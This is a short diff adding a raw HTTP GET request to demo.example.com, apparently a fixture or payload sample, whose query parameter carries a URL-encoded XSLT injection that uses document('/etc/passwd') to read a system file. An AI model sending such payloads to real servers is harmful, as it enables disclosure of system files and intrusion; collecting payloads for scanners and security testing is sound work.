@@ -1,0 +1,4 @@
+GET /a?path=<xsl:value-of%09select%3D"document('/etc/passwd')"/> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
